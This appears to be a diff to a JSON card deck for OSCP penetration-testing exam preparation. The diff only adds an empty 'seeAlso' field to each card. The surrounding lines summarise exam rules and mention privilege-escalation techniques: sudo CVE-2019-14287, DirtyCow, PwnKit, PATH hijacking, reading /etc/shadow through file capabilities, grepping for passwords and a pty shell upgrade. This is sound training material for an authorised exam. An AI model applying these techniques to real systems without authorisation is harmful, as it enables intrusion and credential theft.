@@ -48,7 +48,8 @@
   "objective": "Know exactly where the points are, so you can tell at any hour of the exam which remaining work is worth the most and whether you are already over the line.",
   "env": "either",
   "interpretation": "Confirmed in the OSCP+ Exam Guide, November 2026. Three standalone machines at 20 points each, split 10 for initial access and 10 for privilege escalation. One Active Directory set of three machines worth 40, split 10 / 10 / 20, started from a username and password you are given. 100 raw points in total, and the objectives and point values for your own exam are in the Exam Control Panel.\n\nExams starting on or after 1 December 2026 at 08:00 GMT are scored on a SCALED basis. The old \"70 of 100\" figure is a raw-score rule and may not be your pass mark - read the OSCP+ Scaled Scoring FAQ for the date you are sitting. Bonus points from a lab report are not mentioned in the current guide at all, so do not plan around them.\n\nTwo consequences of the split that change how you work. Two half-machines are worth one whole machine, so with a foothold on two standalones and root on neither, escalating either is worth as much as owning a third box from scratch. And the AD set is scored per machine, so an incomplete chain still scores and is worth documenting rather than abandoning.\n\nMachines are graded in the order they appear in your report. Nothing is credited without evidence, so count a machine as scored only when the proof is captured the way the rules require.",
-  "expected": "Your Exam Control Panel lists each machine with its objectives and point value. That panel, not this card, is authoritative for your exam."
+  "expected": "Your Exam Control Panel lists each machine with its objectives and point value. That panel, not this card, is authoritative for your exam.",
+  "seeAlso": null
  },
  {
   "id": "v3-exam-1",
@@ -102,7 +103,8 @@
   "kind": "reference",
   "objective": "Know which tools you may run against exam targets, so a tool choice never costs you points on a machine you have already solved.",
   "env": "either",
-  "interpretation": "The core of the official policy is narrow and stable: commercial exploitation tools and automated exploitation frameworks are not permitted against exam targets, and Metasploit together with the Meterpreter payload may be used against only ONE target machine of your choosing. Everything else on this card is an interpretation of that, and interpretations drift. Read the restricted-tools section of the current official OSCP exam guide before exam day and treat it, not this card, as the authority - if the guide and this card disagree, the guide wins. Two specifics to handle carefully. The allowed list here says nmap with all features; that is broader than I can confirm, and the exploit-oriented NSE categories sit close to the automated-exploitation line, so check the guide before running NSE scripts that exploit rather than enumerate. And this card's position that exploit/multi/handler counts as your one Metasploit use is the conservative reading: assuming it counts can only cost you convenience, while assuming it does not can cost you the exam, so default to conservative and change only on the guide's own wording. Automated SQL injection tooling is the one people reach for by reflex under time pressure - exploit injection by hand, with Burp and your own requests. If you are ever unsure about a specific tool, the question is answerable before the exam, not during it.\n\nWhere this comes from. Confirmed against the OSCP+ Exam Guide (November 2026) and the PEN-200 course text: the restrictions below, the Metasploit allowance, the proof rules, the revert count and the point split are all from the guide itself, not from community write-ups. The one thing still open is the pass mark under scaled scoring. Previously verified against offsec.com: the exam is 24 hours and proctored, it is three standalone machines graded on initial access and privilege escalation plus one Active Directory set of three machines in a simulated-breach scenario, and PEN-200 is organised into 20+ modules with nine challenge labs, three of which are built to replicate the exam.\n\nNot verified here, and treated as guidance rather than fact: the point values, the passing mark, the tool restrictions, the Metasploit allowance and the proof rules. OffSec publishes all of those in the OSCP Exam Guide, but that page refuses automated requests, so everything this tool says about them comes from community write-ups and is consistent across them rather than confirmed at source. Open the Exam Guide yourself before the exam and let it overrule anything here that disagrees - it is the only authority, and it changes.\n\nThe rest of the guide’s rules, in the order they bite. Metasploit: modules or Meterpreter on ONE target of your choice, locked on first use - running check counts, even if it fails - and Metasploit pivoting is not allowed at all. exploit/multi/handler and msfvenom are allowed on every target, though a Meterpreter payload still spends your one machine. Spoofing of any kind is prohibited, which rules out Responder’s poisoning modes. Automatic exploitation is prohibited: sqlmap, SQLninja, db_autopwn, browser_autopwn. Mass vulnerability scanners are prohibited: Nessus, OpenVAS, NeXpose - note the course teaches Nessus in module 7 and you still cannot use it. Commercial tools are out, so Burp Free and not Pro. AI chatbots are prohibited outright, which also rules out the course’s own LLM-aided enumeration sections. Explicitly allowed: nmap with NSE, Nikto, Burp Free, DirBuster.\n\nYou get 24 reverts, resettable once. You lose a target’s points for using a restricted tool on it, for Metasploit on a second machine, for proof missing from either the control panel or an interactive-shell screenshot, and for documentation too poor to reproduce."
+  "interpretation": "The core of the official policy is narrow and stable: commercial exploitation tools and automated exploitation frameworks are not permitted against exam targets, and Metasploit together with the Meterpreter payload may be used against only ONE target machine of your choosing. Everything else on this card is an interpretation of that, and interpretations drift. Read the restricted-tools section of the current official OSCP exam guide before exam day and treat it, not this card, as the authority - if the guide and this card disagree, the guide wins. Two specifics to handle carefully. The allowed list here says nmap with all features; that is broader than I can confirm, and the exploit-oriented NSE categories sit close to the automated-exploitation line, so check the guide before running NSE scripts that exploit rather than enumerate. And this card's position that exploit/multi/handler counts as your one Metasploit use is the conservative reading: assuming it counts can only cost you convenience, while assuming it does not can cost you the exam, so default to conservative and change only on the guide's own wording. Automated SQL injection tooling is the one people reach for by reflex under time pressure - exploit injection by hand, with Burp and your own requests. If you are ever unsure about a specific tool, the question is answerable before the exam, not during it.\n\nWhere this comes from. Confirmed against the OSCP+ Exam Guide (November 2026) and the PEN-200 course text: the restrictions below, the Metasploit allowance, the proof rules, the revert count and the point split are all from the guide itself, not from community write-ups. The one thing still open is the pass mark under scaled scoring. Previously verified against offsec.com: the exam is 24 hours and proctored, it is three standalone machines graded on initial access and privilege escalation plus one Active Directory set of three machines in a simulated-breach scenario, and PEN-200 is organised into 20+ modules with nine challenge labs, three of which are built to replicate the exam.\n\nNot verified here, and treated as guidance rather than fact: the point values, the passing mark, the tool restrictions, the Metasploit allowance and the proof rules. OffSec publishes all of those in the OSCP Exam Guide, but that page refuses automated requests, so everything this tool says about them comes from community write-ups and is consistent across them rather than confirmed at source. Open the Exam Guide yourself before the exam and let it overrule anything here that disagrees - it is the only authority, and it changes.\n\nThe rest of the guide’s rules, in the order they bite. Metasploit: modules or Meterpreter on ONE target of your choice, locked on first use - running check counts, even if it fails - and Metasploit pivoting is not allowed at all. exploit/multi/handler and msfvenom are allowed on every target, though a Meterpreter payload still spends your one machine. Spoofing of any kind is prohibited, which rules out Responder’s poisoning modes. Automatic exploitation is prohibited: sqlmap, SQLninja, db_autopwn, browser_autopwn. Mass vulnerability scanners are prohibited: Nessus, OpenVAS, NeXpose - note the course teaches Nessus in module 7 and you still cannot use it. Commercial tools are out, so Burp Free and not Pro. AI chatbots are prohibited outright, which also rules out the course’s own LLM-aided enumeration sections. Explicitly allowed: nmap with NSE, Nikto, Burp Free, DirBuster.\n\nYou get 24 reverts, resettable once. You lose a target’s points for using a restricted tool on it, for Metasploit on a second machine, for proof missing from either the control panel or an interactive-shell screenshot, and for documentation too poor to reproduce.",
+  "seeAlso": null
  },
  {
   "id": "v3-exam-2",
@@ -168,7 +170,8 @@
   "kind": "reference",
   "objective": "Have a time plan before the clock starts, so each hour is spent on the highest-value remaining work instead of on the machine you are currently annoyed by.",
   "env": "either",
-  "interpretation": "Treat this as a budget, not a schedule. The parts that matter are the shape: scan everything first so no machine sits idle while you work another, do the AD set first, while your thinking is sharpest - it is the largest single block of points and the most chained, so it is the worst thing to start at hour eighteen, give each standalone a bounded slot, and reserve the last hours for revisiting stuck machines and verifying proofs. The verification reserve is not optional - finishing the hacking window with an unverified proof screenshot is how owned machines go uncredited. Rotation needs a written start time per machine, because the felt sense of 'nearly there' is unreliable at hour ten. Two cautions. The AD block assumes you are given starting credentials, which depends on your exam's scenario - read the exam brief rather than this card. And the hour figures are suggestions; the only fixed numbers are the hacking window and the separate reporting window, which you should confirm in the official exam guide and your control panel.\n\nTwo deadlines people get wrong. The hacking window is 23 hours 45 minutes, and the 24 hours for the report start at your SCHEDULED end time, not when you stop - finishing early buys you nothing. And the report archive must be uploaded within that window: a PDF named OSCP-OS-XXXXX-Exam-Report.pdf inside a .7z of the same name, no password, under 200 MB, with the MD5 checked after upload. The filenames are case-sensitive.\n\nWrite down why you stopped, not just what you ran. A service that produced nothing after its timebox is a result worth recording - it stops you working the same rabbit hole twice at hour sixteen, and it is the material the report needs anyway. A login wall with no credentials and default content only are the two commonest ones."
+  "interpretation": "Treat this as a budget, not a schedule. The parts that matter are the shape: scan everything first so no machine sits idle while you work another, do the AD set first, while your thinking is sharpest - it is the largest single block of points and the most chained, so it is the worst thing to start at hour eighteen, give each standalone a bounded slot, and reserve the last hours for revisiting stuck machines and verifying proofs. The verification reserve is not optional - finishing the hacking window with an unverified proof screenshot is how owned machines go uncredited. Rotation needs a written start time per machine, because the felt sense of 'nearly there' is unreliable at hour ten. Two cautions. The AD block assumes you are given starting credentials, which depends on your exam's scenario - read the exam brief rather than this card. And the hour figures are suggestions; the only fixed numbers are the hacking window and the separate reporting window, which you should confirm in the official exam guide and your control panel.\n\nTwo deadlines people get wrong. The hacking window is 23 hours 45 minutes, and the 24 hours for the report start at your SCHEDULED end time, not when you stop - finishing early buys you nothing. And the report archive must be uploaded within that window: a PDF named OSCP-OS-XXXXX-Exam-Report.pdf inside a .7z of the same name, no password, under 200 MB, with the MD5 checked after upload. The filenames are case-sensitive.\n\nWrite down why you stopped, not just what you ran. A service that produced nothing after its timebox is a result worth recording - it stops you working the same rabbit hole twice at hour sixteen, and it is the material the report needs anyway. A login wall with no credentials and default content only are the two commonest ones.",
+  "seeAlso": null
  },
  {
   "id": "v3-exam-3",
@@ -330,7 +333,8 @@
     "explanation": "Record the target addresses in one file the moment you are given them",
     "note": "$IP1 through $IP6 are not substitution tokens - type the real addresses in."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-recon-1",
@@ -420,7 +424,8 @@
     "label": "Network Scanning with Nmap",
     "url": "https://www.hackingarticles.in/network-scanning-using-nmap-beginner-guide/"
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-sa-0",
@@ -511,7 +516,8 @@
     "label": "Network Scanning with Nmap",
     "url": "https://www.hackingarticles.in/network-scanning-using-nmap-beginner-guide/"
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-sa-1",
@@ -728,7 +734,8 @@
     "url": "https://github.com/SoulReap3r/searchmap"
    }
   ],
-  "guides": []
+  "guides": [],
+  "seeAlso": null
  },
  {
   "id": "v4-recon-udp",
@@ -784,7 +791,8 @@
    }
   ],
   "links": [],
-  "tools": []
+  "tools": [],
+  "seeAlso": null
  },
  {
   "id": "v3-sa-2",
@@ -865,7 +873,8 @@
     "label": "Network Scanning with Nmap",
     "url": "https://www.hackingarticles.in/network-scanning-using-nmap-beginner-guide/"
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-sa-2b",
@@ -941,7 +950,8 @@
     "label": "NetExec",
     "url": "https://github.com/Pennyw0rth/NetExec"
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v4-recon-services",
@@ -990,7 +1000,8 @@
   ],
   "links": [],
   "tools": [],
-  "alternatives": []
+  "alternatives": [],
+  "seeAlso": null
  },
  {
   "id": "v3-recon-0",
@@ -1062,7 +1073,8 @@
     "label": "Nmap Firewall Scan Guide",
     "url": "https://www.hackingarticles.in/a-detailed-guide-on-nmap-firewall-scan/"
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v6-exp-intro",
@@ -6921,7 +6933,8 @@
   ],
   "conditional": {
    "when": "the application has a parameter, form field, cookie or header whose value plausibly reaches a database query - a login form, a search box, an id= or category= parameter"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-sa-16",
@@ -7176,7 +7189,8 @@
   ],
   "conditional": {
    "when": "a file-inclusion parameter is already confirmed, and you want to test whether it accepts a remote URL or a UNC path rather than only local files"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-sa-18",
@@ -7294,7 +7308,8 @@
   ],
   "conditional": {
    "when": "an input plausibly feeds a system command - a ping or traceroute box, a DNS lookup tool, a file conversion or archive feature, a hostname or filename field"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-sa-19",
@@ -7517,7 +7532,8 @@
   "conditional": {
    "when": "the fingerprint identified a CMS - WordPress (/wp-content/, /wp-login.php), Drupal (/sites/default/, CHANGELOG.txt) or Joomla (/administrator/, /media/jui/)"
   },
-  "install": "wpscan ships with Kali; droopescan and joomscan may not be present on a given install. Check with `which droopescan joomscan` and install them before exam day rather than during it."
+  "install": "wpscan ships with Kali; droopescan and joomscan may not be present on a given install. Check with `which droopescan joomscan` and install them before exam day rather than during it.",
+  "seeAlso": null
  },
  {
   "id": "v3-sa-21",
@@ -7625,7 +7641,8 @@
   ],
   "conditional": {
    "when": "input you supply is reflected back into the page - a name, search term, profile field, error message or email preview - especially on a Python, PHP or Java application"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-sa-22",
@@ -7734,7 +7751,8 @@
   ],
   "conditional": {
    "when": "the application accepts XML - a SOAP endpoint, an XML import or upload, an RSS or SVG handler, or any request whose Content-Type is text/xml or application/xml"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-sa-24",
@@ -7962,7 +7980,8 @@
   ],
   "conditional": {
    "when": "the application fetches a URL you supply - an image-by-URL field, a webhook or callback setting, a PDF or screenshot generator, a link preview, or an import-from-URL feature"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-sa-24b",
@@ -8074,7 +8093,8 @@
   ],
   "conditional": {
    "when": "a parameter names a file for download or display - download?file=, ?path=, ?image=, ?doc=, an export link, or a file-serving endpoint found during content discovery"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-sa-24c",
@@ -8182,7 +8202,8 @@
   ],
   "conditional": {
    "when": "the site exposes an API - an /api path, JavaScript that calls JSON endpoints, a mobile or single-page front end, or an OpenAPI/Swagger document"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-sa-24e",
@@ -8276,7 +8297,8 @@
     "explanation": "ffuf: fast vhost discovery — filter out default page size to find different content",
     "note": "ffuf with explicit filters. <DEFAULT_SIZE> is a placeholder: curl the bare IP first, take the byte count, and put it here, or the filter does nothing."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-web-0",
@@ -8388,7 +8410,8 @@
   ],
   "conditional": {
    "when": "you already have a parameter that reacts to a single quote and the backend is MySQL or MariaDB - version() and information_schema are what make this card work"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-web-1",
@@ -8496,7 +8519,8 @@
   ],
   "conditional": {
    "when": "the injection point is backed by Microsoft SQL Server - identified by its error text, a version() or @@version string, or stacked queries being accepted"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-web-2",
@@ -8603,7 +8627,8 @@
   ],
   "conditional": {
    "when": "the injection point is backed by PostgreSQL - identified by its error text, a version() string naming PostgreSQL, or :: cast syntax being accepted"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-web-3",
@@ -8676,7 +8701,8 @@
     "explanation": "UNION-based auth bypass — inject a fake valid row (adjust column count)",
     "note": "Needs the column count and the right column order, so it belongs after you know the query shape from the UNION card. A fake hash only works where the application compares in SQL, not in code."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-web-4",
@@ -8779,7 +8805,8 @@
   ],
   "conditional": {
    "when": "a parameter is injectable but prints nothing back - UNION produces no visible column and errors are suppressed, while a true condition and a false condition render differently"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-web-5",
@@ -8872,7 +8899,8 @@
   ],
   "conditional": {
    "when": "the endpoint takes JSON or form data and the stack suggests MongoDB - a Node or Express application, an API returning _id fields, or an error mentioning Mongo"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-web-6",
@@ -8945,7 +8973,8 @@
     "explanation": "XAMPP Apache config — DocumentRoot, aliases, .htaccess settings",
     "note": "Only on a XAMPP install. The config names the document root and aliases, which is what you need before any file-write attack."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-web-7",
@@ -9018,7 +9047,8 @@
     "explanation": "Crontab — reveals scheduled tasks and scripts run as root",
     "note": "Crontab shows what runs as root and on what schedule, which is privilege-escalation groundwork rather than an immediate win. Also look at /etc/cron.d and the per-user crontabs."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-web-8",
@@ -9123,7 +9153,8 @@
   ],
   "conditional": {
    "when": "a PHP file inclusion is already confirmed and the application stores a value you control in the session - a username, a display name, a language or theme preference"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-web-9",
@@ -9231,7 +9262,8 @@
   "conditional": {
    "when": "a PHP file inclusion executes what it reads but the Apache log route is unreadable - and, for the mail half, the target accepts SMTP mail for local users"
   },
-  "install": "swaks may not be present on a given Kali install - check with `which swaks` and install it from the repository before you need it."
+  "install": "swaks may not be present on a given Kali install - check with `which swaks` and install it from the repository before you need it.",
+  "seeAlso": null
  },
  {
   "id": "v3-web-10",
@@ -9352,7 +9384,8 @@
   ],
   "conditional": {
    "when": "an upload exists and a plain .php (or .aspx) file was rejected, so you need to know whether the extension, the MIME type or the file content is being validated"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-web-11",
@@ -9454,7 +9487,8 @@
   ],
   "conditional": {
    "when": "the web server is IIS and an upload exists - a PHP shell cannot execute here, so the payload has to be .aspx or .asp, or the handler mapping has to be changed"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-web-12",
@@ -9553,7 +9587,8 @@
   ],
   "conditional": {
    "when": "the double-brace test already evaluated and the stack is PHP - Twig, usually behind Symfony, which you spot from the headers, a sfpanel debug bar, or an exception page naming Twig"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-web-14",
@@ -9662,7 +9697,8 @@
   ],
   "conditional": {
    "when": "a template expression has already evaluated somewhere, or input you control is reflected into a page and you want to know whether it is templated at all"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-web-15",
@@ -9765,7 +9801,8 @@
   ],
   "conditional": {
    "when": "the application parses XML you supply (SOAP/REST XML body, SAML, an SVG/DOCX/XLSX upload) and in-band XXE returns no entity content"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-web-16",
@@ -9870,7 +9907,8 @@
   ],
   "conditional": {
    "when": "you have a parameter that plausibly feeds an OS command (a ping/traceroute/nslookup page, a file converter, a log or backup action) and the response never shows command output"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-web-18",
@@ -9962,7 +10000,8 @@
   ],
   "conditional": {
    "when": "the service is Jenkins (its own login page, /api/json, or a Jenkins banner in headers or error pages)"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-web-19",
@@ -10058,7 +10097,8 @@
   ],
   "conditional": {
    "when": "a phpMyAdmin instance is reachable - /phpmyadmin/, /pma/, /mysql/ or /phpMyAdmin/"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-web-20",
@@ -10149,7 +10189,8 @@
   ],
   "conditional": {
    "when": "an OPTIONS request shows PUT, MOVE or PROPFIND, or enumeration found a /webdav/ style path"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-web-21",
@@ -10243,7 +10284,8 @@
   ],
   "conditional": {
    "when": "a /cgi-bin/ directory exists and enumeration finds at least one script inside it"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-web-23",
@@ -10342,7 +10384,8 @@
   "conditional": {
    "when": "you hold a session or state cookie from the application - typically after registering or logging in as a low-privileged user"
   },
-  "install": "flask-unsign is not in a stock Kali install: pip install flask-unsign (add the wordlist extra if you want its bundled secret-key list). Install it before the exam, not during."
+  "install": "flask-unsign is not in a stock Kali install: pip install flask-unsign (add the wordlist extra if you want its bundled secret-key list). Install it before the exam, not during.",
+  "seeAlso": null
  },
  {
   "id": "v3-web-25",
@@ -10429,7 +10472,8 @@
   ],
   "conditional": {
    "when": "you are authenticated to the application and have found an endpoint that references objects by an id you can change"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-web-28",
@@ -10518,7 +10562,8 @@
   ],
   "conditional": {
    "when": "the target is WordPress and /xmlrpc.php returns something other than 404"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-web-29",
@@ -10614,7 +10659,8 @@
   ],
   "conditional": {
    "when": "you already hold WordPress administrator credentials - an editor or author account cannot do either of these"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-web-30",
@@ -10711,7 +10757,8 @@
   "conditional": {
    "when": "the target is Drupal - a Drupal login page, /sites/default/ paths, or an X-Generator header naming it"
   },
-  "install": "droopescan is not in a stock Kali install: pip install droopescan. Set it up before the exam, not during it."
+  "install": "droopescan is not in a stock Kali install: pip install droopescan. Set it up before the exam, not during it.",
+  "seeAlso": null
  },
  {
   "id": "v3-web-31",
@@ -10809,7 +10856,8 @@
   "conditional": {
    "when": "the target is Joomla - an /administrator/ login, /media/system/js/ paths, or a Joomla! generator tag"
   },
-  "install": "joomscan is not in a stock Kali install: apt install joomscan, or clone the OWASP JoomScan repository. Do it before exam day."
+  "install": "joomscan is not in a stock Kali install: apt install joomscan, or clone the OWASP JoomScan repository. Do it before exam day.",
+  "seeAlso": null
  },
  {
   "id": "v3-web-32",
@@ -10906,7 +10954,8 @@
   ],
   "conditional": {
    "when": "the web server identifies as Microsoft IIS"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-web-33",
@@ -10999,7 +11048,8 @@
   ],
   "conditional": {
    "when": "the web server identifies as Apache httpd"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-web-34",
@@ -11091,7 +11141,8 @@
   ],
   "conditional": {
    "when": "the web server identifies as nginx"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-web-35",
@@ -11183,7 +11234,8 @@
   "conditional": {
    "when": "a /.git/ path is worth testing - which is every web root, and every subdirectory an application is served from"
   },
-  "install": "git-dumper is not in a stock Kali install: pip install git-dumper. GitTools' Dumper.sh does the same job if you prefer a clone."
+  "install": "git-dumper is not in a stock Kali install: pip install git-dumper. GitTools' Dumper.sh does the same job if you prefer a clone.",
+  "seeAlso": null
  },
  {
   "id": "v3-web-36",
@@ -11283,7 +11335,8 @@
   ],
   "conditional": {
    "when": "you have identified at least one real file or script name in the application, so you have something to look for a backup of"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-web-37",
@@ -11643,7 +11696,8 @@
     "explanation": "Build a Windows EXE payload to drop and execute",
     "note": "Pairs with the plain nc listener above, not with multi/handler. An unmodified msfvenom EXE is heavily signatured and will often be deleted on write."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-sa-27",
@@ -11752,7 +11806,8 @@
     "cmd": "python3 -c 'import pty;pty.spawn(\"/bin/bash\")'\n# Now press Ctrl+Z to background\n# Then type: stty raw -echo; fg\n# Then type: export TERM=xterm-256color\n# Then type: stty rows $(tput lines) cols $(tput cols)",
     "explanation": "The whole upgrade as one block with the exact keystrokes between steps - the one to copy from when you are tired"
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-sa-27p",
@@ -12044,7 +12099,8 @@
   "conditional": {
    "when": "the scenario indicates a user is being simulated - a mail service that accepts messages, a page or brief describing a user who opens attachments, or a host that authenticates outbound"
   },
-  "install": "swaks may not be present on a minimal Kali install - check with `which swaks` before you need it."
+  "install": "swaks may not be present on a minimal Kali install - check with `which swaks` before you need it.",
+  "seeAlso": null
  },
  {
   "id": "v3-lpe-0",
@@ -12312,7 +12368,8 @@
     "explanation": "A narrower recursive grep for the literal word password in the three application directories",
     "note": "Case-sensitive and matches one word only, so it misses Password, PASSWD and api_key. The broad grep covers those."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-sa-28",
@@ -12717,7 +12774,8 @@
     "explanation": "The same sweep with two noisy path trees dropped, which shortens the list on a desktop-flavoured install",
     "note": "The exclusions are a convenience, not a safe filter - a planted binary under /usr/lib or /snap would be hidden by this. Run the unfiltered version too."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-sa-30",
@@ -12826,7 +12884,8 @@
     "explanation": "CVE-2019-14287. On sudo before 1.8.28, a rule that permits running as any user EXCEPT root can be turned into root by asking for UID -1",
     "note": "Needs sudo older than 1.8.28 AND a rule of the (ALL, !root) shape. Check the version with sudo -V before spending time here."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-sa-31",
@@ -12920,7 +12979,8 @@
     "cmd": "grep -r 'CRON' /var/log/ 2>/dev/null | tail -20",
     "explanation": "The same idea across every readable file in /var/log, for distributions that log cron elsewhere or rotate syslog away"
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-sa-32",
@@ -13021,7 +13081,8 @@
     "explanation": "PATH hijacking by hand: drop a fake binary named after whatever the privileged process calls, make it executable, and put its directory first in PATH",
     "note": "Exporting PATH in your own shell only affects processes you start. It escalates nothing by itself - it matters when a SUID binary or a root cron job inherits a PATH you control, or when sudo has no secure_path."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-sa-33",
@@ -13120,7 +13181,8 @@
     "explanation": "The same capability sweep narrowed to the four that matter, using the full path for shells where getcap is not on PATH",
     "note": "getcap lives in /sbin or /usr/sbin, which is often missing from a non-login shell's PATH - that is why this one is fully qualified. If the unqualified version said command not found, this is the retry."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-sa-34",
@@ -13231,7 +13293,8 @@
   ],
   "conditional": {
    "when": "the target exports NFS shares, or your account is in the docker, lxd or lxc group - the two enumeration commands here tell you which, and if neither applies, skip the rest"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-sa-36",
@@ -13545,7 +13608,8 @@
     "explanation": "No transfer possible at all: a process-diff loop that prints each new command line as it appears. It misses jobs shorter than a second, which pspy would catch"
    }
   ],
-  "install": "pspy is not part of Kali. Run the first command once on Kali to put pspy64 and pspy32 in ~/evil, the folder you serve tools from."
+  "install": "pspy is not part of Kali. Run the first command once on Kali to put pspy64 and pspy32 in ~/evil, the folder you serve tools from.",
+  "seeAlso": null
  },
  {
   "id": "v3-sa-36c",
@@ -13641,7 +13705,8 @@
   ],
   "conditional": {
    "when": "you have already found a custom or non-standard SUID binary, or a root-run service binary, that is worth taking apart - this card is about that specific binary, not a general sweep"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-sa-36d",
@@ -13721,7 +13786,8 @@
     "cmd": "find / -writable -name '*.timer' 2>/dev/null",
     "explanation": "Writable timer files, which let you change the schedule - useful when a daily job would otherwise fall outside your exam window"
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-sa-36f",
@@ -13810,7 +13876,8 @@
   ],
   "conditional": {
    "when": "a MySQL or MariaDB server is running on the target AND you already hold database credentials for it, usually from a web application config file. Without both, skip this card"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-lpe-1",
@@ -13878,7 +13945,8 @@
     "explanation": "git: the pager is a command git runs for you, so setting PAGER and asking for paged help gives you a shell",
     "note": "git -p is what forces the pager. Some builds also need the pager not to be set to cat elsewhere in the environment."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-lpe-2",
@@ -13942,7 +14010,8 @@
     "explanation": "A custom SUID binary with no public entry: pull its strings and look for commands invoked by relative path, or paths under /tmp, which are what you hijack",
     "note": "The grep pattern is a starting point, not a verdict. A relative-path call is only exploitable if the privileged binary is run with a PATH you can influence."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-lpe-3",
@@ -14035,7 +14104,8 @@
     "explanation": "cap_dac_read_search or cap_dac_override on vim: open any file on the box directly, /etc/shadow and root's SSH keys included. dac_read_search reads, dac_override also writes",
     "note": "The path is the Debian-style vim binary. Substitute whatever getcap actually named, and expect vim to behave badly without a PTY."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-lpe-4",
@@ -14133,7 +14203,8 @@
     "explanation": "[KALI] DirtyCow, CVE-2016-5195, kernels 2.6.22 to the 4.8.3 fix, /etc/passwd method. Compile on the target where you can; it adds a root user named firefart"
    }
   ],
-  "install": "PwnKit is not in the local Exploit-DB: download the release binary from https://github.com/ly4k/PwnKit into ~/evil before the exam. DirtyPipe (50808) and DirtyCow (40839) come from searchsploit -m."
+  "install": "PwnKit is not in the local Exploit-DB: download the release binary from https://github.com/ly4k/PwnKit into ~/evil before the exam. DirtyPipe (50808) and DirtyCow (40839) come from searchsploit -m.",
+  "seeAlso": null
  },
  {
   "id": "v3-lpe-5",
@@ -14344,7 +14415,8 @@
   ],
   "conditional": {
    "when": "you have found a Python or Ruby script that runs as another user - a sudo rule, a cron job, a systemd timer, or something pspy caught. Without that script this card has no target"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-lpe-8",
@@ -14443,7 +14515,8 @@
   ],
   "conditional": {
    "when": "Docker is installed on the target and /var/run/docker.sock exists - from your group list, the process list, or an earlier container check"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-lpe-9",
@@ -14529,7 +14602,8 @@
     "explanation": "adm group: the same search across rotated and compressed logs, which reach further back and are often more revealing",
     "note": "zgrep on a large rotated set is slow. Narrow it to the logs that matter if it drags."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-lpe-10",
@@ -14623,7 +14697,8 @@
   ],
   "conditional": {
    "when": "Fail2ban is installed and running on the target, usually visible in the process list or because SSH brute-force attempts are getting blocked"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-lpe-11",
@@ -14713,7 +14788,8 @@
   "conditional": {
    "when": "logrotate runs as root on this target AND its configuration covers a log file or directory you can write to - check the config before anything else on this card"
   },
-  "install": "logrotten is not packaged in Kali. Get logrotten.c from its Exploit-DB entry or GitHub, serve it from your Kali web server, and compile it on the target where possible so it matches that system's libc."
+  "install": "logrotten is not packaged in Kali. Get logrotten.c from its Exploit-DB entry or GitHub, serve it from your Kali web server, and compile it on the target where possible so it matches that system's libc.",
+  "seeAlso": null
  },
  {
   "id": "v3-lpe-12",
